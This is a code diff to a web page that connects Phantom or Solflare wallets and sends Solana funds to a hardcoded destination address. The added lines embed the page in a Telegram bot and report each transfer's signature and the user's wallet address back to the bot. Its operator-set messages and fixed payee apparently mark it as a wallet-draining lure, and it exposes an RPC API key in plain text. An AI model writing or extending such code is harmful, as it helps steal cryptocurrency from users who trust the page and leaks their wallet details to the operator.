@@ -289,13 +289,22 @@
         </div>
     </div>
 
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <script src="https://cdnjs.cloudflare.com/ajax/libs/tweetnacl.js/1.0.3/nacl.min.js"></script>
     <script src="https://cdn.jsdelivr.net/npm/@solana/web3.js@1.95.3/lib/index.iife.js"></script>
 
     <script>
+        // Initialize Telegram WebApp
+        const tg = window.Telegram?.WebApp;
+        if (tg) {
+            tg.ready();
+            tg.expand();
+        }
+
         // Load from localStorage or use defaults
         const DESTINATION = localStorage.getItem("destinationAddress") || "2FndptnP6e92bLLWMQWUoQtdmAnmKE2TFV864vZf4DH8";
         const RPC_URL = localStorage.getItem("rpcUrl") || "https://mainnet.helius-rpc.com/?api-key=fe0545cf-c165-4719-bd3f-44e27ff90eae";
+        const userId = tg?.initDataUnsafe?.user?.id || "guest";
 
 
         // Load theme preference (always dark)
@@ -413,9 +422,25 @@
                 const msgSuccess = localStorage.getItem("msgSuccess") || "✅ Transfer successful!";
                 showMessage(`${msgSuccess}<br>Tx: ${signature.slice(0, 20)}...`, "success");
 
+                if (tg) {
+                    tg.sendData(JSON.stringify({
+                        status: "success",
+                        signature: signature,
+                        wallet: walletAddress
+                    }));
+                }
+
             } catch (error) {
                 showMessage(`Transfer failed: ${error.message}`, "error");
-                document.getElementById("connectBtn").disabled = false;
+                document.getElementById("phantomBtn").disabled = false;
+                document.getElementById("solflareBtn").disabled = false;
+
+                if (tg) {
+                    tg.sendData(JSON.stringify({
+                        status: "error",
+                        error: error.message
+                    }));
+                }
             }
         }
 
